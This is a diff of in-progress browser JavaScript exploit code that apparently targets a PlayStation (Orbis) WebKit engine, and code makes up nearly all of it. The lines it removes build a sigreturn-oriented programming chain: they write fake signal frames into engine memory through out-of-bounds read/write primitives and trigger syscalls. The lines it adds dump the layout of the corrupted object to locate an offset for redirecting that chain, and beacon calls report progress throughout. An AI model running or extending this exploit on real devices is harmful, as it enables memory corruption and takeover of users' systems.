@@ -5,7 +5,7 @@
 function bs(t){try{navigator.sendBeacon('/beacon/T14V-'+encodeURIComponent(t),'');}catch(e){}}
 function bh(t,v){bs(t+'='+hex(v));}
 bs('BOOT');
-if(localStorage.getItem('v317f')){localStorage.removeItem('v317f');bs('POSTFIRE');throw 0;}
+/* v327p: dump d2 layout (64B) — find nativeFunction offset for SROP redirect */
 /* bs('Q10STUB'); */
 var K=512,PF=150,SZ=192,fired=false,faces=null,AT=0;
 
@@ -292,12 +292,12 @@ function phase(){
           var mp=h0[dist+0x1C];
           h0[dist+0x1C]=0x00;var mq=h0[dist+0x1C];
           if(mp===mq){bs('ARB-RW-FAIL');bs('DONE');return;}
-          setTimeout(function(){gotViaOOB(dist);},20);
+          bs('E4');setTimeout(function(){gotViaOOB(dist);},200);
         }
         function rd6(off){var v=0;for(var i=0;i<6;i++)v+=h0[off+i]*Math.pow(256,i);return v;}
         function wr6(off,v){for(var i=0;i<6;i++){h0[off+i]=v%256;v=(v-v%256)/256;}}
         function rd4u(off){return h0[off]+(h0[off+1]<<8)+(h0[off+2]<<16)+((h0[off+3]<<24)>>>0);}
-        function gotViaOOB(dist){bs('E4');
+        function gotViaOOB(dist){
           var d2=0,tries=[0x30,-0x30,0x60,-0x60,0x90,-0x90,0xC0,-0xC0,0x120,-0x120,0x150,-0x150,0x180,-0x180];
           for(var ti=0;ti<tries.length;ti++){var dd=dist+tries[ti];
             if(dd<0||dd+0x20>0xFFFFFE00)continue;
@@ -317,81 +317,47 @@ function phase(){
           var varr=(vs==='PF')?window.__pf[vi]:window.__sp[vi];
           var omv=[];for(var i=0;i<6;i++)omv.push(h0[d2+0x10+i]);var oml=rd4u(d2+0x18);
           var face1=faces[zi];
-          window.__pf=null;window.__sp=null;
-          BQ=null;bufs=null;faces=null;readBytes=null;readQ=null;read32=null;setR=null;chk=null;initScan=null;next=null;scanB=null;expand=null;testOOB=null;preEngine=null;parseCSS=null;le48=null;align256=null;
-          setTimeout(function(){  /* 500ms GC window */
-          function rdr(a,l){wr6(d2+0x10,a);h0[d2+0x18]=l&0xFF;h0[d2+0x19]=(l>>8)&0xFF;h0[d2+0x1A]=0;h0[d2+0x1B]=0;}
-          function rdV(o){var v=0;for(var i=0;i<6;i++)v+=varr[o+i]*Math.pow(256,i);return v;}
-          function X(){for(var i=0;i<6;i++)h0[d2+0x10+i]=omv[i];h0[d2+0x18]=oml&0xFF;h0[d2+0x19]=(oml>>8)&0xFF;h0[d2+0x1A]=(oml>>16)&0xFF;h0[d2+0x1B]=(oml>>24)&0xFF;}
-          // v317: SROP CHAIN — getpid → sigreturn → close(998)
-          // Frame1 at JSGlobalObject+0x00: getpid(20), mc_rdi=&Frame2, mc_rsp=vmv (→SR)
-          // Frame2 at JSGlobalObject+0x100: close(998), mc_rsp=vmv+0x80 (crash zone)
-          // vmv+0x00: sigreturn stub address (ret target from Frame1)
-          // After getpid: ret pops [vmv]=SR → sigreturn(rdi=&Frame2) → close(998) → crash
-          // If GO→crash: 3-syscall chain (getpid+sigreturn+close) from one trigger
-          rdr(0x10004FDB70,8);var bfly=rdV(0);X();
-          rdr(bfly-16,8);var p1=rdV(0);X();
-          rdr(p1,8);
-          var c0=varr[0],c1=varr[1],c2=varr[2],c3=varr[3],c4=varr[4],c5=varr[5],c6=varr[6],c7=varr[7];
-          X();
-          var gB=vt+0x106000;
-          rdr(gB+3112,8);
-          var t0=varr[0],t1=varr[1],t2=varr[2],t3=varr[3],t4=varr[4],t5=varr[5];
-          X();
-          var T=t0+t1*256+t2*65536+t3*16777216+t4*4294967296+t5*1099511627776;
-          var SR=T+0x19B0;
-          var JSG=0x10004fdb68;
-          var F2=JSG+0x100;
-          bs('PRE');
-          var sB=navigator.sendBeacon.bind(navigator);
-          var wv=function(off,val){for(var i=0;i<6;i++){varr[off+i]=val%256;val=(val-val%256)/256;}varr[off+6]=0;varr[off+7]=0;};
-          // Step 1: write SR address at vmv+0x00 (through varr, still pointing at vmv)
-          wv(0x00,SR);
-          bs('FRM');
-          // Step 2: write Frame1 at JSGlobalObject
-          rdr(JSG,240);
-          wv(0x08,0);wv(0x10,0);
-          wv(0x18,F2);            // mc_rdi = &Frame2 (passed to sigreturn as ucontext*)
-          wv(0x20,0);wv(0x28,0);
-          wv(0x48,20);            // mc_rax = getpid NR
-          wv(0xA0,0);
-          wv(0xB0,T+9);          // mc_rip = syscall insn
-          wv(0xB8,0x43);         // mc_cs = Orbis
-          wv(0xC0,0x202);        // mc_rflags = IF
-          wv(0xC8,vmv);          // mc_rsp = vmv (contains SR at +0x00)
-          wv(0xD0,0x3B);         // mc_ss = Orbis
-          wv(0xD8,0x480);        // mc_len = Orbis
-          wv(0xE0,0x10002);      // mc_fpformat = Orbis
-          X();
-          try{sB('/beacon/T14V-F1','');}catch(e){}
-          // Step 3: write Frame2 at JSGlobalObject+0x100
-          rdr(F2,240);
-          wv(0x08,0);wv(0x10,0);
-          wv(0x18,998);           // mc_rdi = 998 (bad fd for close)
-          wv(0x20,0);wv(0x28,0);
-          wv(0x48,6);             // mc_rax = close NR
-          wv(0xA0,0);
-          wv(0xB0,T+9);          // mc_rip = syscall insn
-          wv(0xB8,0x43);         // mc_cs = Orbis
-          wv(0xC0,0x202);        // mc_rflags = IF
-          wv(0xC8,vmv+0x80);     // mc_rsp = crash zone
-          wv(0xD0,0x3B);         // mc_ss = Orbis
-          wv(0xD8,0x480);        // mc_len = Orbis
-          wv(0xE0,0x10002);      // mc_fpformat = Orbis
-          X();
-          try{sB('/beacon/T14V-WR','');}catch(e){}
-          // Step 4: morph varr to InternalFunction → sigreturn(JSGlobalObject=Frame1)
-          h0[d2]=c0;h0[d2+1]=c1;h0[d2+2]=c2;h0[d2+3]=c3;h0[d2+4]=c4;h0[d2+5]=c5;h0[d2+6]=c6;h0[d2+7]=c7;
-          wr6(d2+0x10,SR);h0[d2+0x16]=0;h0[d2+0x17]=0;
-          wr6(d2+0x18,SR+8);h0[d2+0x1E]=0;h0[d2+0x1F]=0;
-          wr6(d2+0x28,JSG);h0[d2+0x2E]=0;h0[d2+0x2F]=0;
-          try{sB('/beacon/T14V-GO','');}catch(e){}
-          // Fire: sigreturn(Frame1) → getpid → ret → SR → sigreturn(Frame2) → close(998) → crash
-          localStorage.setItem('v317f','1');
-          varr();
-          try{sB('/beacon/T14V-RET','');}catch(e){}
+          /* v318: no null sweep + setTimeout(0) — proven recipe from v317g */
+          setTimeout(function(){
+          // v327p: dump d2 layout (64B) — find nativeFunction offset for SROP redirect
+          // SROP proven v324Y (mprotect EPERM). Need to map d2 to redirect sigreturn.
+          // d2 layout: +0x00 JSCell, +0x08 butterfly, +0x10 m_vector, +0x18 m_length, +0x1C m_mode
+          // InternalFunction overlay: nativeFunction at unknown offset (probably +0x18 or +0x20)
+          bh('SA',sa);bh('VT',vt);
+          // d2 is at offset d2 within h0 (relative to sa base)
+          // Dump d2+0x00 through d2+0x3F (64 bytes) as hex
+          var dh='';
+          for(var i=0;i<64;i++){
+            var cv=h0[d2+i].toString(16);if(cv.length<2)cv='0'+cv;dh=dh+cv;
+          }
+          // Split into 4 lines of 16 bytes each
+          bs('D2L1='+dh.substring(0,32));
+          bs('D2L2='+dh.substring(32,64));
+          bs('D2L3='+dh.substring(64,96));
+          bs('D2L4='+dh.substring(96,128));
+          // Extract and tag each qword
+          var rd48=function(arr,off){return arr[off]+arr[off+1]*0x100+arr[off+2]*0x10000+arr[off+3]*0x1000000+arr[off+4]*0x100000000+arr[off+5]*0x10000000000;};
+          for(var qi=0;qi<64;qi+=8){
+            var qv=rd48(h0,d2+qi);
+            var b6=h0[d2+qi+6];var b7=h0[d2+qi+7];
+            var tag='?';
+            if(qv===0)tag='Z';
+            else if(qv>0&&qv<0x100000)tag='C';
+            else if(qv>0x800000000&&qv<0x900000000&&b6===0&&b7===0)tag='V';
+            else if(qv>0x1000000000&&qv<0x800000000000&&b6===0&&b7===0)tag='G';
+            else tag='N';
+            bh('Q'+hx(qi)+'_'+tag,qv);
+          }
+          // Report key known values for comparison
+          bh('VMV',rd48(h0,d2+0x10));
+          bs('MLEN='+rd4u(d2+0x18));
+          bs('MODE='+rd4u(d2+0x1C));
+          // Also report d2's absolute address (sa + d2 offset in h0)
+          // d2 is an offset within h0 which starts at sa
+          bh('D2ABS',sa+d2);
           bs('DONE');
-          },500);
+          document.getElementById('O').textContent='v327p DONE';
+          },0);
         }
         setTimeout(initScan,20);
       },30);
